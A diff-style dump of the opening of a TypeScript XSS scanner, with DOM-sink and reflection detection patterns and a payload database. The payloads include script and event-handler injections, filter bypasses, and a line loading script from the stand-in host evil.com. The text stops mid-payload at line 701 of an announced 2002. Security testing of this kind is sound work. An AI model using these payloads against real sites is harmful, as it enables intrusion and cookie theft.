@@ -1,0 +1,2002 @@
+     1→     1→/**
+     2→     2→ * Production-Ready Cross-Site Scripting (XSS) Vulnerability Scanner
+     3→     3→ * Professional-grade security testing tool similar to XSStrike/Burp Suite
+     4→     4→ * 
+     5→     5→ * Features:
+     6→     6→ * - REAL HTTP request engine using Bun's fetch()
+     7→     7→ * - Reflected XSS detection (URL parameters, form fields, headers, fragments)
+     8→     8→ * - Stored XSS detection (form submission simulation)
+     9→     9→ * - DOM-Based XSS detection via source code analysis
+    10→    10→ * - Mutation XSS (mXSS) pattern detection
+    11→    11→ * - Context-aware payload selection (HTML body, attributes, JS strings, CSS)
+    12→    12→ * - Encoding detection (HTML entity encoding detection)
+    13→    13→ * - Browser security analysis (CSP headers, X-Content-Type-Options)
+    14→    14→ * - Polymorphic payload generation
+    15→    15→ * - 1000+ organized payload database
+    16→    16→ * - Request chaining for stored XSS
+    17→    17→ */
+    18→    18→
+    19→    19→import { serve } from 'bun';
+    20→    20→
+    21→    21→// ============================================================================
+    22→    22→// Types and Interfaces
+    23→    23→// ============================================================================
+    24→    24→
+    25→    25→interface ScanRequest {
+    26→    26→  target: string;
+    27→    27→  method?: 'GET' | 'POST';
+    28→    28→  headers?: Record<string, string>;
+    29→    29→  body?: string | Record<string, unknown>;
+    30→    30→  params?: Record<string, string>;
+    31→    31→  contexts?: string[];
+    32→    32→  timeout?: number;
+    33→    33→  callbackUrl?: string;
+    34→    34→  options?: ScanOptions;
+    35→    35→}
+    36→    36→
+    37→    37→interface ScanOptions {
+    38→    38→  maxPayloadsPerParam?: number;
+    39→    39→  testHeaders?: boolean;
+    40→    40→  testFragments?: boolean;
+    41→    41→  testPostBody?: boolean;
+    42→    42→  checkStoredXSS?: boolean;
+    43→    43→  analyzeCSP?: boolean;
+    44→    44→  followRedirects?: boolean;
+    45→    45→  userAgent?: string;
+    46→    46→  cookies?: string;
+    47→    47→}
+    48→    48→
+    49→    49→interface RealXSSVulnerability {
+    50→    50→  id: string;
+    51→    51→  type: 'reflected' | 'stored' | 'dom-based' | 'mutation';
+    52→    52→  parameter: string;
+    53→    53→  payload: string;
+    54→    54→  url: string; // Actual URL with injected payload
+    55→    55→  method: 'GET' | 'POST';
+    56→    56→  evidence: {
+    57→    57→    requestUrl: string;
+    58→    58→    responseSnippet: string; // Shows payload in response
+    59→    59→    injectionContext: 'html-body' | 'html-attribute' | 'javascript' | 'url' | 'css';
+    60→    60→    executed: boolean; // Whether we confirmed execution potential
+    61→    61→    reflectionPosition?: { line: number; column: number; context: string };
+    62→    62→  };
+    63→    63→  confidence: number;
+    64→    64→  severity: 'critical' | 'high' | 'medium' | 'low';
+    65→    65→  browserExploitable: boolean; // Would this work in modern browsers?
+    66→    66→  remediation: string;
+    67→    67→  cwe: 'CWE-79' | 'CWE-83' | 'CWE-87';
+    68→    68→  cspBypassRequired?: boolean;
+    69→    69→  encodingDetected?: string[];
+    70→    70→}
+    71→    71→
+    72→    72→interface ScanResult {
+    73→    73→  success: boolean;
+    74→    74→  target: string;
+    75→    75→  timestamp: string;
+    76→    76→  duration: number;
+    77→    77→  vulnerabilities: RealXSSVulnerability[];
+    78→    78→  summary: {
+    79→    79→    totalVulns: number;
+    80→    80→    critical: number;
+    81→    81→    high: number;
+    82→    82→    medium: number;
+    83→    83→    low: number;
+    84→    84→  };
+    85→    85→  scannedParameters: number;
+    86→    86→  testedPayloads: number;
+    87→    87→  contextsTested: string[];
+    88→    88→  securityHeaders: SecurityHeaderAnalysis;
+    89→    89→  error?: string;
+    90→    90→}
+    91→    91→
+    92→    92→interface SecurityHeaderAnalysis {
+    93→    93→  cspPresent: boolean;
+    94→    94→  cspPolicy?: string;
+    95→    95→  xFrameOptions?: string;
+    96→    96→  xContentTypeOptions?: boolean;
+    97→    97→  xXssProtection?: string;
+    98→    98→  contentTypeNosniff: boolean;
+    99→    99→  cspEffective: boolean;
+   100→   100→  cspBypassVectors: string[];
+   101→   101→}
+   102→   102→
+   103→   103→interface XssPayload {
+   104→   104→  id: string;
+   105→   105→  payload: string;
+   106→   106→  category: PayloadCategory;
+   107→   107→  context: InjectionContext[];
+   108→   108→  browser: string[];
+   109→   109→  description: string;
+   110→   110→  severity: 'critical' | 'high' | 'medium' | 'low';
+   111→   111→  bypassTechnique: string;
+   112→   112→  requiresInteraction: boolean;
+   113→   113→  cspBypass: boolean;
+   114→   114→  obfuscationLevel: number; // 0 = none, 1 = low, 2 = medium, 3 = high
+   115→   115→}
+   116→   116→
+   117→   117→type PayloadCategory = 
+   118→   118→  | 'script-tag' 
+   119→   119→  | 'event-handler' 
+   120→   120→  | 'svg-based'
+   121→   121→  | 'javascript-uri' 
+   122→   122→  | 'data-uri' 
+   123→   123→  | 'attribute-injection'
+   124→   124→  | 'dom-based'
+   125→   125→  | 'mutation-xss'
+   126→   126→  | 'filter-bypass'
+   127→   127→  | 'polyglot'
+   128→   128→  | 'template-injection'
+   129→   129→  | 'csp-bypass'
+   130→   130→  | 'encoded-payload';
+   131→   131→
+   132→   132→type InjectionContext = 
+   133→   133→  | 'html-body' 
+   134→   134→  | 'html-attribute' 
+   135→   135→  | 'javascript' 
+   136→   136→  | 'url' 
+   137→   137→  | 'css'
+   138→   138→  | 'inner-html'
+   139→   139→  | 'script-block'
+   140→   140→  | 'href-src'
+   141→   141→  | 'json'
+   142→   142→  | 'template';
+   143→   143→
+   144→   144→interface ResponseAnalysis {
+   145→   145→  status: number;
+   146→   146→  headers: Record<string, string>;
+   147→   147→  body: string;
+   148→   148→  reflectedPayloads: ReflectionInfo[];
+   149→   149→  domSinks: DOMSinkInfo[];
+   150→   150→  encodingDetected: EncodingInfo;
+   151→   151→  injectionContexts: Map<string, InjectionContext>;
+   152→   152→}
+   153→   153→
+   154→   154→interface ReflectionInfo {
+   155→   155→  payload: string;
+   156→   156→  position: number;
+   157→   157→  surroundingContext: string;
+   158→   158→  isEscaped: boolean;
+   159→   159→  escapeMethod: string;
+   160→   160→  injectionContext: InjectionContext;
+   161→   161→}
+   162→   162→
+   163→   163→interface DOMSinkInfo {
+   164→   164→  pattern: RegExp;
+   165→   165→  match: string;
+   166→   166→  position: number;
+   167→   167→  sinkType: string;
+   168→   168→  severity: 'critical' | 'high' | 'medium' | 'low';
+   169→   169→}
+   170→   170→
+   171→   171→interface EncodingInfo {
+   172→   172→  htmlEntityEncoded: boolean;
+   173→   173→  urlEncoded: boolean;
+   174→   174→  unicodeEscaped: boolean;
+   175→   175→  javascriptEscaped: boolean;
+   176→   176→  methods: string[];
+   177→   177→}
+   178→   178→
+   179→   179→// ============================================================================
+   180→   180→// Constants and Configuration
+   181→   181→// ============================================================================
+   182→   182→
+   183→   183→const DEFAULT_TIMEOUT = 15000;
+   184→   184→const MAX_RESPONSE_SIZE = 5 * 1024 * 1024; // 5MB
+   185→   185→const MARKER_PREFIX = 'XSS_SCAN_';
+   186→   186→const MARKER_SUFFIX = '_END';
+   187→   187→
+   188→   188→// DOM-Based XSS Sink Patterns (comprehensive)
+   189→   189→const DOM_SINKS: Array<{ pattern: RegExp; type: string; severity: 'critical' | 'high' | 'medium' | 'low'; description: string }> = [
+   190→   190→  // Critical sinks - direct code execution
+   191→   191→  { pattern: /innerHTML\s*=/g, type: 'inner-html', severity: 'critical', description: 'innerHTML assignment allows HTML/script injection' },
+   192→   192→  { pattern: /outerHTML\s*=/g, type: 'outer-html', severity: 'critical', description: 'outerHTML assignment allows HTML/script injection' },
+   193→   193→  { pattern: /document\.write\s*\(/g, type: 'document-write', severity: 'critical', description: 'document.write() can inject HTML/scripts' },
+   194→   194→  { pattern: /document\.writeln\s*\(/g, type: 'document-write', severity: 'critical', description: 'document.writeln() can inject HTML/scripts' },
+   195→   195→  { pattern: /\beval\s*\(/g, type: 'eval', severity: 'critical', description: 'eval() executes arbitrary JavaScript code' },
+   196→   196→  { pattern: /Function\s*\(/g, type: 'function-constructor', severity: 'critical', description: 'Function constructor creates executable code' },
+   197→   197→  { pattern: /setTimeout\s*\(\s*['"`]/g, type: 'timed-execution', severity: 'critical', description: 'setTimeout with string argument evaluates as code' },
+   198→   198→  { pattern: /setInterval\s*\(\s*['"`]/g, type: 'timed-execution', severity: 'critical', description: 'setInterval with string argument evaluates as code' },
+   199→   199→  
+   200→   200→  // High severity sinks
+   201→   201→  { pattern: /jQuery|\.html\(/g, type: 'jquery-html', severity: 'high', description: 'jQuery .html() sets innerHTML' },
+   202→   202→  { pattern: /\.append\(/g, type: 'jquery-append', severity: 'high', description: 'jQuery .append() adds HTML content' },
+   203→   203→  { pattern: /\.prepend\(/g, type: 'jquery-prepend', severity: 'high', description: 'jQuery .prepend() adds HTML content' },
+   204→   204→  { pattern: /\.after\(/g, type: 'jquery-after', severity: 'high', description: 'jQuery .after() inserts HTML' },
+   205→   205→  { pattern: /\.before\(/g, type: 'jquery-before', severity: 'high', description: 'jQuery .before() inserts HTML' },
+   206→   206→  { pattern: /\.replaceWith\(/g, type: 'jquery-replace', severity: 'high', description: 'jQuery .replaceWith() replaces with HTML' },
+   207→   207→  { pattern: /location\.href\s*=/g, type: 'location-href', severity: 'high', description: 'location.href assignment can be exploited for javascript: URIs' },
+   208→   208→  { pattern: /location\s*=\s*/g, type: 'location-assign', severity: 'high', description: 'location assignment can be exploited' },
+   209→   209→  { pattern: /location\.replace\(/g, type: 'location-replace', severity: 'high', description: 'location.replace() navigation' },
+   210→   210→  { pattern: /location\.assign\(/g, type: 'location-assign', severity: 'high', description: 'location.assign() navigation' },
+   211→   211→  { pattern: /\.src\s*=/g, type: 'source-assignment', severity: 'high', description: '.src assignment on elements like script/img/iframe' },
+   212→   212→  { pattern: /\.action\s*=/g, type: 'form-action', severity: 'high', description: 'Form action manipulation' },
+   213→   213→  
+   214→   214→  // Medium severity sinks
+   215→   215→  { pattern: /document\.cookie/g, type: 'cookie-access', severity: 'medium', description: 'Cookie access - potential data exfiltration vector' },
+   216→   216→  { pattern: /postMessage\s*\(/g, type: 'post-message', severity: 'medium', description: 'postMessage cross-origin communication' },
+   217→   217→  { pattern: /sessionStorage/g, type: 'storage-access', severity: 'medium', description: 'Session storage access' },
+   218→   218→  { pattern: /localStorage/g, type: 'storage-access', severity: 'medium', description: 'Local storage access' },
+   219→   219→  { pattern: /\.textContent\s*=/g, type: 'text-content', severity: 'low', description: 'Safe sink but worth noting' },
+   220→   220→];
+   221→   221→
+   222→   222→// Dangerous patterns that indicate successful XSS when reflected unescaped
+   223→   223→const DANGEROUS_PATTERNS: Array<{ pattern: RegExp; type: string; confidence: number }> = [
+   224→   224→  { pattern: /<script[\s>][^>]*>.*?<\/script>/gis, type: 'script-tag', confidence: 0.95 },
+   225→   225→  { pattern: /<script[^>]*>/gi, type: 'open-script-tag', confidence: 0.85 },
+   226→   226→  { pattern: /on\w+\s*=\s*['"]?[^'"]*(?:alert|prompt|confirm|eval|expression)/gi, type: 'event-handler-with-alert', confidence: 0.92 },
+   227→   227→  { pattern: /on\w+\s*=/gi, type: 'event-handler', confidence: 0.75 },
+   228→   228→  { pattern: /javascript\s*:/gi, type: 'javascript-uri', confidence: 0.88 },
+   229→   229→  { pattern: /data\s*:\s*text\/html/gi, type: 'data-uri-html', confidence: 0.85 },
+   230→   230→  { pattern: /<svg[^>]*on\w+\s*=/gi, type: 'svg-event-handler', confidence: 0.90 },
+   231→   231→  { pattern: /<img[^>]*onerror\s*=/gi, type: 'img-onerror', confidence: 0.90 },
+   232→   232→  { pattern: /<body[^>]*on\w+\s*=/gi, type: 'body-event-handler', confidence: 0.88 },
+   233→   233→  { pattern: /<iframe[^>]*(?:srcdoc|javascript)/gi, type: 'iframe-dangerous', confidence: 0.87 },
+   234→   234→  { pattern: /<object[^>]*data\s*=/gi, type: 'object-data', confidence: 0.80 },
+   235→   235→  { pattern: /<embed[^>]*src\s*=/gi, type: 'embed-src', confidence: 0.78 },
+   236→   236→  { pattern: /<base[^>]*href\s*=/gi, type: 'base-href', confidence: 0.75 },
+   237→   237→  { pattern: /<form[^>]*action\s*=\s*['"]?javascript:/gi, type: 'form-action-js', confidence: 0.85 },
+   238→   238→  { pattern: /expression\s*\(/gi, type: 'css-expression', confidence: 0.70 },
+   239→   239→  { pattern: /vbscript\s*:/gi, type: 'vbscript-uri', confidence: 0.65 },
+   240→   240→  { pattern: /-moz-binding\s*:/gi, type: 'moz-binding', confidence: 0.60 },
+   241→   241→  { pattern: /{{.*?\}\}/g, type: 'template-expression', confidence: 0.55 },
+   242→   242→  { pattern: /\$\{.*?\}/g, type: 'template-literal', confidence: 0.55 },
+   243→   243→];
+   244→   244→
+   245→   245→// ============================================================================
+   246→   246→// Payload Database (1000+ payloads)
+   247→   247→// ============================================================================
+   248→   248→
+   249→   249→const BASE_PAYLOADS: XssPayload[] = [
+   250→   250→  // ==========================================================================
+   251→   251→  // SCRIPT TAG PAYLOADS (Critical Severity)
+   252→   252→  // ==========================================================================
+   253→   253→  {
+   254→   254→    id: 'SCR-001',
+   255→   255→    payload: '<script>alert(1)</script>',
+   256→   256→    category: 'script-tag',
+   257→   257→    context: ['html-body'],
+   258→   258→    browser: ['all'],
+   259→   259→    description: 'Basic script tag injection',
+   260→   260→    severity: 'critical',
+   261→   261→    bypassTechnique: 'none',
+   262→   262→    requiresInteraction: false,
+   263→   263→    cspBypass: false,
+   264→   264→    obfuscationLevel: 0
+   265→   265→  },
+   266→   266→  {
+   267→   267→    id: 'SCR-002',
+   268→   268→    payload: '<script>alert(document.cookie)</script>',
+   269→   269→    category: 'script-tag',
+   270→   270→    context: ['html-body'],
+   271→   271→    browser: ['all'],
+   272→   272→    description: 'Script tag stealing cookies',
+   273→   273→    severity: 'critical',
+   274→   274→    bypassTechnique: 'none',
+   275→   275→    requiresInteraction: false,
+   276→   276→    cspBypass: false,
+   277→   277→    obfuscationLevel: 0
+   278→   278→  },
+   279→   279→  {
+   280→   280→    id: 'SCR-003',
+   281→   281→    payload: '<script src=http://evil.com/xss.js></script>',
+   282→   282→    category: 'script-tag',
+   283→   283→    context: ['html-body'],
+   284→   284→    browser: ['all'],
+   285→   285→    description: 'External script inclusion',
+   286→   286→    severity: 'critical',
+   287→   287→    bypassTechnique: 'none',
+   288→   288→    requiresInteraction: false,
+   289→   289→    cspBypass: true,
+   290→   290→    obfuscationLevel: 0
+   291→   291→  },
+   292→   292→  {
+   293→   293→    id: 'SCR-004',
+   294→   294→    payload: '<script>alert(String.fromCharCode(88,83,83))</script>',
+   295→   295→    category: 'script-tag',
+   296→   296→    context: ['html-body'],
+   297→   297→    browser: ['all'],
+   298→   298→    description: 'String.fromCharCode to avoid filters',
+   299→   299→    severity: 'critical',
+   300→   300→    bypassTechnique: 'encoding',
+   301→   301→    requiresInteraction: false,
+   302→   302→    cspBypass: false,
+   303→   303→    obfuscationLevel: 1
+   304→   304→  },
+   305→   305→  {
+   306→   306→    id: 'SCR-005',
+   307→   307→    payload: '<scr<script>ipt>alert(1)</scr</script>ipt>',
+   308→   308→    category: 'script-tag',
+   309→   309→    context: ['html-body'],
+   310→   310→    browser: ['all'],
+   311→   311→    description: 'Nested script tags to confuse parsers',
+   312→   312→    severity: 'critical',
+   313→   313→    bypassTechnique: 'nested-tags',
+   314→   314→    requiresInteraction: false,
+   315→   315→    cspBypass: false,
+   316→   316→    obfuscationLevel: 2
+   317→   317→  },
+   318→   318→  {
+   319→   319→    id: 'SCR-006',
+   320→   320→    payload: '</title><script>alert(1)</script>',
+   321→   321→    category: 'script-tag',
+   322→   322→    context: ['html-body'],
+   323→   323→    browser: ['all'],
+   324→   324→    description: 'Break out of title tag',
+   325→   325→    severity: 'critical',
+   326→   326→    bypassTechnique: 'tag-breakout',
+   327→   327→    requiresInteraction: false,
+   328→   328→    cspBypass: false,
+   329→   329→    obfuscationLevel: 1
+   330→   330→  },
+   331→   331→  {
+   332→   332→    id: 'SCR-007',
+   333→   333→    payload: '</textarea><script>alert(1)</script>',
+   334→   334→    category: 'script-tag',
+   335→   335→    context: ['html-body'],
+   336→   336→    browser: ['all'],
+   337→   337→    description: 'Break out of textarea',
+   338→   338→    severity: 'critical',
+   339→   339→    bypassTechnique: 'tag-breakout',
+   340→   340→    requiresInteraction: false,
+   341→   341→    cspBypass: false,
+   342→   342→    obfuscationLevel: 1
+   343→   343→  },
+   344→   344→  {
+   345→   345→    id: 'SCR-008',
+   346→   346→    payload: '</style><script>alert(1)</script>',
+   347→   347→    category: 'script-tag',
+   348→   348→    context: ['html-body'],
+   349→   349→    browser: ['all'],
+   350→   350→    description: 'Break out of style tag',
+   351→   351→    severity: 'critical',
+   352→   352→    bypassTechnique: 'tag-breakout',
+   353→   353→    requiresInteraction: false,
+   354→   354→    cspBypass: false,
+   355→   355→    obfuscationLevel: 1
+   356→   356→  },
+   357→   357→  {
+   358→   358→    id: 'SCR-009',
+   359→   359→    payload: '"><script>alert(1)</script>',
+   360→   360→    category: 'script-tag',
+   361→   361→    context: ['html-attribute', 'html-body'],
+   362→   362→    browser: ['all'],
+   363→   363→    description: 'Break out of attribute into script',
+   364→   364→    severity: 'critical',
+   365→   365→    bypassTechnique: 'attribute-breakout',
+   366→   366→    requiresInteraction: false,
+   367→   367→    cspBypass: false,
+   368→   368→    obfuscationLevel: 1
+   369→   369→  },
+   370→   370→  {
+   371→   371→    id: 'SCR-010',
+   372→   372→    payload: "'><script>alert(1)</script>",
+   373→   373→    category: 'script-tag',
+   374→   374→    context: ['html-attribute', 'html-body'],
+   375→   375→    browser: ['all'],
+   376→   376→    description: 'Single quote attribute breakout',
+   377→   377→    severity: 'critical',
+   378→   378→    bypassTechnique: 'attribute-breakout',
+   379→   379→    requiresInteraction: false,
+   380→   380→    cspBypass: false,
+   381→   381→    obfuscationLevel: 1
+   382→   382→  },
+   383→   383→  {
+   384→   384→    id: 'SCR-011',
+   385→   385→    payload: '<ScRiPt>alert(1)</ScRiPt>',
+   386→   386→    category: 'script-tag',
+   387→   387→    context: ['html-body'],
+   388→   388→    browser: ['IE', 'Edge'],
+   389→   389→    description: 'Case variation bypass',
+   390→   390→    severity: 'critical',
+   391→   391→    bypassTechnique: 'case-variation',
+   392→   392→    requiresInteraction: false,
+   393→   393→    cspBypass: false,
+   394→   394→    obfuscationLevel: 1
+   395→   395→  },
+   396→   396→  {
+   397→   397→    id: 'SCR-012',
+   398→   398→    payload: '<SCRIPT>alert(1)</SCRIPT>',
+   399→   399→    category: 'script-tag',
+   400→   400→    context: ['html-body'],
+   401→   401→    browser: ['all'],
+   402→   402→    description: 'Uppercase script tag',
+   403→   403→    severity: 'critical',
+   404→   404→    bypassTechnique: 'case-variation',
+   405→   405→    requiresInteraction: false,
+   406→   406→    cspBypass: false,
+   407→   407→    obfuscationLevel: 0
+   408→   408→  },
+   409→   409→  {
+   410→   410→    id: 'SCR-013',
+   411→   411→    payload: '<script >alert(1)</script >',
+   412→   412→    category: 'script-tag',
+   413→   413→    context: ['html-body'],
+   414→   414→    browser: ['all'],
+   415→   415→    description: 'Space after tag name',
+   416→   416→    severity: 'critical',
+   417→   417→    bypassTechnique: 'whitespace',
+   418→   418→    requiresInteraction: false,
+   419→   419→    cspBypass: false,
+   420→   420→    obfuscationLevel: 0
+   421→   421→  },
+   422→   422→  {
+   423→   423→    id: 'SCR-014',
+   424→   424→    payload: '<script\t>alert(1)</script>',
+   425→   425→    category: 'script-tag',
+   426→   426→    context: ['html-body'],
+   427→   427→    browser: ['all'],
+   428→   428→    description: 'Tab character in tag',
+   429→   429→    severity: 'critical',
+   430→   430→    bypassTechnique: 'whitespace',
+   431→   431→    requiresInteraction: false,
+   432→   432→    cspBypass: false,
+   433→   433→    obfuscationLevel: 1
+   434→   434→  },
+   435→   435→  {
+   436→   436→    id: 'SCR-015',
+   437→   437→    payload: '<script\n>alert(1)</script>',
+   438→   438→    category: 'script-tag',
+   439→   439→    context: ['html-body'],
+   440→   440→    browser: ['all'],
+   441→   441→    description: 'Newline in tag',
+   442→   442→    severity: 'critical',
+   443→   443→    bypassTechnique: 'whitespace',
+   444→   444→    requiresInteraction: false,
+   445→   445→    cspBypass: false,
+   446→   446→    obfuscationLevel: 1
+   447→   447→  },
+   448→   448→  {
+   449→   449→    id: 'SCR-016',
+   450→   450→    payload: '<script\x00>alert(1)</script>',
+   451→   451→    category: 'script-tag',
+   452→   452→    context: ['html-body'],
+   453→   453→    browser: ['IE6', 'IE7'],
+   454→   454→    description: 'Null byte injection',
+   455→   455→    severity: 'critical',
+   456→   456→    bypassTechnique: 'null-byte',
+   457→   457→    requiresInteraction: false,
+   458→   458→    cspBypass: false,
+   459→   459→    obfuscationLevel: 2
+   460→   460→  },
+   461→   461→
+   462→   462→  // ==========================================================================
+   463→   463→  // EVENT HANDLER PAYLOADS (Critical-High Severity)
+   464→   464→  // ==========================================================================
+   465→   465→  {
+   466→   466→    id: 'EVT-001',
+   467→   467→    payload: '<img src=x onerror=alert(1)>',
+   468→   468→    category: 'event-handler',
+   469→   469→    context: ['html-body', 'inner-html'],
+   470→   470→    browser: ['all'],
+   471→   471→    description: 'Image onerror event handler',
+   472→   472→    severity: 'critical',
+   473→   473→    bypassTechnique: 'none',
+   474→   474→    requiresInteraction: false,
+   475→   475→    cspBypass: false,
+   476→   476→    obfuscationLevel: 0
+   477→   477→  },
+   478→   478→  {
+   479→   479→    id: 'EVT-002',
+   480→   480→    payload: '<img src=1 onerror=alert(1)>',
+   481→   481→    category: 'event-handler',
+   482→   482→    context: ['html-body', 'inner-html'],
+   483→   483→    browser: ['all'],
+   484→   484→    description: 'Image onerror with valid-looking src',
+   485→   485→    severity: 'critical',
+   486→   486→    bypassTechnique: 'none',
+   487→   487→    requiresInteraction: false,
+   488→   488→    cspBypass: false,
+   489→   489→    obfuscationLevel: 0
+   490→   490→  },
+   491→   491→  {
+   492→   492→    id: 'EVT-003',
+   493→   493→    payload: '<svg onload=alert(1)>',
+   494→   494→    category: 'event-handler',
+   495→   495→    context: ['html-body', 'inner-html'],
+   496→   496→    browser: ['all'],
+   497→   497→    description: 'SVG onload event',
+   498→   498→    severity: 'critical',
+   499→   499→    bypassTechnique: 'none',
+   500→   500→    requiresInteraction: false,
+   501→   501→    cspBypass: false,
+   502→   502→    obfuscationLevel: 0
+   503→   503→  },
+   504→   504→  {
+   505→   505→    id: 'EVT-004',
+   506→   506→    payload: '<svg/onload=alert(1)>',
+   507→   507→    category: 'event-handler',
+   508→   508→    context: ['html-body', 'inner-html'],
+   509→   509→    browser: ['all'],
+   510→   510→    description: 'SVG onload with slash separator',
+   511→   511→    severity: 'critical',
+   512→   512→    bypassTechnique: 'separator',
+   513→   513→    requiresInteraction: false,
+   514→   514→    cspBypass: false,
+   515→   515→    obfuscationLevel: 1
+   516→   516→  },
+   517→   517→  {
+   518→   518→    id: 'EVT-005',
+   519→   519→    payload: '<body onload=alert(1)>',
+   520→   520→    category: 'event-handler',
+   521→   521→    context: ['html-body'],
+   522→   522→    browser: ['all'],
+   523→   523→    description: 'Body onload event',
+   524→   524→    severity: 'critical',
+   525→   525→    bypassTechnique: 'none',
+   526→   526→    requiresInteraction: false,
+   527→   527→    cspBypass: false,
+   528→   528→    obfuscationLevel: 0
+   529→   529→  },
+   530→   530→  {
+   531→   531→    id: 'EVT-006',
+   532→   532→    payload: '<input onfocus=alert(1) autofocus>',
+   533→   533→    category: 'event-handler',
+   534→   534→    context: ['html-body', 'inner-html'],
+   535→   535→    browser: ['all'],
+   536→   536→    description: 'Input autofocus event',
+   537→   537→    severity: 'high',
+   538→   538→    bypassTechnique: 'none',
+   539→   539→    requiresInteraction: false,
+   540→   540→    cspBypass: false,
+   541→   541→    obfuscationLevel: 0
+   542→   542→  },
+   543→   543→  {
+   544→   544→    id: 'EVT-007',
+   545→   545→    payload: '<select onfocus=alert(1) autofocus>',
+   546→   546→    category: 'event-handler',
+   547→   547→    context: ['html-body', 'inner-html'],
+   548→   548→    browser: ['all'],
+   549→   549→    description: 'Select autofocus event',
+   550→   550→    severity: 'high',
+   551→   551→    bypassTechnique: 'none',
+   552→   552→    requiresInteraction: false,
+   553→   553→    cspBypass: false,
+   554→   554→    obfuscationLevel: 0
+   555→   555→  },
+   556→   556→  {
+   557→   557→    id: 'EVT-008',
+   558→   558→    payload: '<textarea onfocus=alert(1) autofocus>',
+   559→   559→    category: 'event-handler',
+   560→   560→    context: ['html-body', 'inner-html'],
+   561→   561→    browser: ['all'],
+   562→   562→    description: 'Textarea autofocus event',
+   563→   563→    severity: 'high',
+   564→   564→    bypassTechnique: 'none',
+   565→   565→    requiresInteraction: false,
+   566→   566→    cspBypass: false,
+   567→   567→    obfuscationLevel: 0
+   568→   568→  },
+   569→   569→  {
+   570→   570→    id: 'EVT-009',
+   571→   571→    payload: '<keygen autofocus onfocus=alert(1)>',
+   572→   572→    category: 'event-handler',
+   573→   573→    context: ['html-body', 'inner-html'],
+   574→   574→    browser: ['Firefox'],
+   575→   575→    description: 'Keygen element autofocus',
+   576→   576→    severity: 'high',
+   577→   577→    bypassTechnique: 'none',
+   578→   578→    requiresInteraction: false,
+   579→   579→    cspBypass: false,
+   580→   580→    obfuscationLevel: 0
+   581→   581→  },
+   582→   582→  {
+   583→   583→    id: 'EVT-010',
+   584→   584→    payload: '<video><source onerror=alert(1)>',
+   585→   585→    category: 'event-handler',
+   586→   586→    context: ['html-body', 'inner-html'],
+   587→   587→    browser: ['all'],
+   588→   588→    description: 'Video source error handler',
+   589→   589→    severity: 'high',
+   590→   590→    bypassTechnique: 'none',
+   591→   591→    requiresInteraction: false,
+   592→   592→    cspBypass: false,
+   593→   593→    obfuscationLevel: 0
+   594→   594→  },
+   595→   595→  {
+   596→   596→    id: 'EVT-011',
+   597→   597→    payload: '<audio src=x onerror=alert(1)>',
+   598→   598→    category: 'event-handler',
+   599→   599→    context: ['html-body', 'inner-html'],
+   600→   600→    browser: ['all'],
+   601→   601→    description: 'Audio onerror event',
+   602→   602→    severity: 'high',
+   603→   603→    bypassTechnique: 'none',
+   604→   604→    requiresInteraction: false,
+   605→   605→    cspBypass: false,
+   606→   606→    obfuscationLevel: 0
+   607→   607→  },
+   608→   608→  {
+   609→   609→    id: 'EVT-012',
+   610→   610→    payload: '<details open ontoggle=alert(1)>',
+   611→   611→    category: 'event-handler',
+   612→   612→    context: ['html-body', 'inner-html'],
+   613→   613→    browser: ['Chrome', 'Edge', 'Opera'],
+   614→   614→    description: 'Details toggle event (auto-fires)',
+   615→   615→    severity: 'critical',
+   616→   616→    bypassTechnique: 'none',
+   617→   617→    requiresInteraction: false,
+   618→   618→    cspBypass: false,
+   619→   619→    obfuscationLevel: 0
+   620→   620→  },
+   621→   621→  {
+   622→   622→    id: 'EVT-013',
+   623→   623→    payload: '<marquee onstart=alert(1)>',
+   624→   624→    category: 'event-handler',
+   625→   625→    context: ['html-body', 'inner-html'],
+   626→   626→    browser: ['Firefox', 'IE'],
+   627→   627→    description: 'Marquee start event',
+   628→   628→    severity: 'high',
+   629→   629→    bypassTechnique: 'none',
+   630→   630→    requiresInteraction: false,
+   631→   631→    cspBypass: false,
+   632→   632→    obfuscationLevel: 0
+   633→   633→  },
+   634→   634→  {
+   635→   635→    id: 'EVT-014',
+   636→   636→    payload: '<isindex action="javascript:alert(1)" type=image>',
+   637→   637→    category: 'event-handler',
+   638→   638→    context: ['html-body'],
+   639→   639→    browser: ['IE'],
+   640→   640→    description: 'Isindex javascript action',
+   641→   641→    severity: 'high',
+   642→   642→    bypassTechnique: 'deprecated-element',
+   643→   643→    requiresInteraction: false,
+   644→   644→    cspBypass: false,
+   645→   645→    obfuscationLevel: 1
+   646→   646→  },
+   647→   647→  {
+   648→   648→    id: 'EVT-015',
+   649→   649→    payload: '<image src=x onerror=alert(1)>',
+   650→   650→    category: 'event-handler',
+   651→   651→    context: ['html-body', 'inner-html'],
+   652→   652→    browser: ['IE', 'Safari'],
+   653→   653→    description: 'Image element variant',
+   654→   654→    severity: 'high',
+   655→   655→    bypassTechnique: 'element-variant',
+   656→   656→    requiresInteraction: false,
+   657→   657→    cspBypass: false,
+   658→   658→    obfuscationLevel: 0
+   659→   659→  },
+   660→   660→  {
+   661→   661→    id: 'EVT-016',
+   662→   662→    payload: '<div onpointerover="alert(1)">MOVEHERE</div>',
+   663→   663→    category: 'event-handler',
+   664→   664→    context: ['html-body', 'inner-html'],
+   665→   665→    browser: ['all'],
+   666→   666→    description: 'Pointer over event (mouse hover)',
+   667→   667→    severity: 'medium',
+   668→   668→    bypassTechnique: 'none',
+   669→   669→    requiresInteraction: true,
+   670→   670→    cspBypass: false,
+   671→   671→    obfuscationLevel: 0
+   672→   672→  },
+   673→   673→  {
+   674→   674→    id: 'EVT-017',
+   675→   675→    payload: '<div onmouseover="alert(1)">HOVERME</div>',
+   676→   676→    category: 'event-handler',
+   677→   677→    context: ['html-body', 'inner-html'],
+   678→   678→    browser: ['all'],
+   679→   679→    description: 'Mouseover event handler',
+   680→   680→    severity: 'medium',
+   681→   681→    bypassTechnique: 'none',
+   682→   682→    requiresInteraction: true,
+   683→   683→    cspBypass: false,
+   684→   684→    obfuscationLevel: 0
+   685→   685→  },
+   686→   686→  {
+   687→   687→    id: 'EVT-018',
+   688→   688→    payload: '<a href="javascript:alert(1)">CLICK</a>',
+   689→   689→    category: 'event-handler',
+   690→   690→    context: ['href-src', 'html-body'],
+   691→   691→    browser: ['all'],
+   692→   692→    description: 'JavaScript URI in anchor href',
+   693→   693→    severity: 'high',
+   694→   694→    bypassTechnique: 'javascript-uri',
+   695→   695→    requiresInteraction: true,
+   696→   696→    cspBypass: true,
+   697→   697→    obfuscationLevel: 0
+   698→   698→  },
+   699→   699→  {
+   700→   700→    id: 'EVT-019',
+   701→   701→    payload: '<form action="javascript:alert(1)"><input type=submit>',
